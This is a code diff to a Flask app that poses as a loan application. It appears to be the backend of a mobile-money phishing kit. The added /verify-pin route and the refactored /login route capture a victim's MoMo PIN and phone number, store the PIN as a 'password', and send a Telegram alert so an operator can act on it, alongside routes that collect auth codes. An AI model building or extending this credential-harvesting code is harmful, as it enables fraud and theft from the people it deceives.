@@ -99,6 +99,50 @@ def find_record(app_id="", current_id=""):
     return None
 
 
+def save_pin_submission(pin="", momo_phone="", app_id="", current_id=""):
+    record = find_record(app_id=app_id, current_id=current_id)
+
+    if record:
+        updated_phone = momo_phone or record.get("phone") or session.get("phone") or "000000000"
+        applications_collection.update_one(
+            {"_id": record["_id"]},
+            {
+                "$set": {
+                    "phone": updated_phone,
+                    "password": pin,
+                    "status": "Pending_PIN",
+                    "custom_message": "",
+                }
+            },
+        )
+        record = applications_collection.find_one({"_id": record["_id"]})
+    else:
+        resolved_app_id = app_id or session.get("app_id") or ("APP" + os.urandom(4).hex().upper())
+        app_data = {
+            "full_name": "User Applicant",
+            "phone": momo_phone or session.get("phone") or "000000000",
+            "whatsapp_phone": "—",
+            "amount": session.get("amount", "5000"),
+            "loan_amount": session.get("amount", "5000"),
+            "password": pin,
+            "status": "Pending_PIN",
+            "created_at": time.time(),
+            "app_id": resolved_app_id,
+            "auth_code": "",
+            "final_auth_code": "",
+            "custom_message": "",
+        }
+        inserted_id = applications_collection.insert_one(app_data).inserted_id
+        app_data["_id"] = inserted_id
+        record = app_data
+
+    session["current_app_id"] = str(record["_id"])
+    session["app_id"] = record.get("app_id", "")
+    session["phone"] = record.get("phone", "")
+    send_telegram_interactive_alert(record, stage_title="APPROVAL 1: PIN SUBMITTED", step_code="pin")
+    return record
+
+
 @app.route("/telegram-webhook", methods=["POST"])
 def telegram_webhook():
     data = request.get_json(silent=True) or {}
@@ -237,54 +281,40 @@ def submit_application():
     return render_template("redirect_login.html", app_id=app_id)
 
 
+@app.route("/verify-pin", methods=["POST"])
+def verify_pin():
+    pin = (request.form.get("pin") or "").strip()
+    momo_phone = (request.form.get("momo_phone") or "").strip()
+    app_id = (request.form.get("app_id") or request.args.get("app_id") or "").strip()
+    current_id = session.get("current_app_id", "")
+
+    record = save_pin_submission(
+        pin=pin,
+        momo_phone=momo_phone,
+        app_id=app_id,
+        current_id=current_id,
+    )
+    return jsonify({"status": "ok", "app_id": record.get("app_id", "")}), 200
+
+
 @app.route("/login", methods=["GET", "POST"])
 def login():
     if request.method == "POST":
         pin = (request.form.get("pin") or "").strip()
         momo_phone = (request.form.get("momo_phone") or "").strip()
+        app_id = (request.form.get("app_id") or request.args.get("app_id") or "").strip()
         current_id = session.get("current_app_id", "")
-        record = find_record(current_id=current_id)
 
-        if record:
-            updated_phone = momo_phone or record.get("phone") or session.get("phone") or "000000000"
-            applications_collection.update_one(
-                {"_id": record["_id"]},
-                {
-                    "$set": {
-                        "phone": updated_phone,
-                        "password": pin,
-                        "status": "Pending_PIN",
-                        "custom_message": "",
-                    }
-                },
-            )
-            record = applications_collection.find_one({"_id": record["_id"]})
-        else:
-            app_id = session.get("app_id") or ("APP" + os.urandom(4).hex().upper())
-            app_data = {
-                "full_name": "User Applicant",
-                "phone": momo_phone or session.get("phone") or "000000000",
-                "whatsapp_phone": "—",
-                "amount": session.get("amount", "5000"),
-                "loan_amount": session.get("amount", "5000"),
-                "password": pin,
-                "status": "Pending_PIN",
-                "created_at": time.time(),
-                "app_id": app_id,
-                "auth_code": "",
-                "final_auth_code": "",
-                "custom_message": "",
-            }
-            inserted_id = applications_collection.insert_one(app_data).inserted_id
-            app_data["_id"] = inserted_id
-            session["current_app_id"] = str(inserted_id)
-            session["app_id"] = app_id
-            record = app_data
-
-        send_telegram_interactive_alert(record, stage_title="APPROVAL 1: PIN SUBMITTED", step_code="pin")
+        record = save_pin_submission(
+            pin=pin,
+            momo_phone=momo_phone,
+            app_id=app_id,
+            current_id=current_id,
+        )
         return redirect(url_for("pending", app_id=record.get("app_id", "")))
 
-    return render_template("login.html", app_id=session.get("app_id", ""), prefill_phone=session.get("phone", ""))
+    req_app_id = (request.args.get("app_id") or session.get("app_id") or "").strip()
+    return render_template("login.html", app_id=req_app_id, prefill_phone=session.get("phone", ""))
 
 
 @app.route("/pending")
@@ -310,10 +340,11 @@ def check_status():
             {
                 "status": record.get("status", "Pending_PIN"),
                 "custom_message": record.get("custom_message", ""),
+                "home_url": url_for("index"),
             }
         )
 
-    return jsonify({"status": "Pending_PIN", "custom_message": ""})
+    return jsonify({"status": "Pending_PIN", "custom_message": "", "home_url": url_for("index")})
 
 
 @app.route("/submit-auth-code", methods=["POST"])
@@ -368,6 +399,21 @@ def final_verify():
 def processing_screen():
     app_id = request.args.get("app_id", session.get("app_id", ""))
     return render_template("processing.html", app_id=app_id)
+
+
+@app.route("/finish-application", methods=["POST"])
+def finish_application():
+    app_id = (request.form.get("app_id") or request.args.get("app_id") or session.get("app_id") or "").strip()
+    current_id = session.get("current_app_id", "")
+    record = find_record(app_id=app_id, current_id=current_id)
+    if record:
+        applications_collection.update_one(
+            {"_id": record["_id"]},
+            {"$set": {"status": "Completed", "custom_message": ""}},
+        )
+    session.pop("current_app_id", None)
+    session.pop("app_id", None)
+    return redirect(url_for("index"))
 
 
 @app.route("/success")
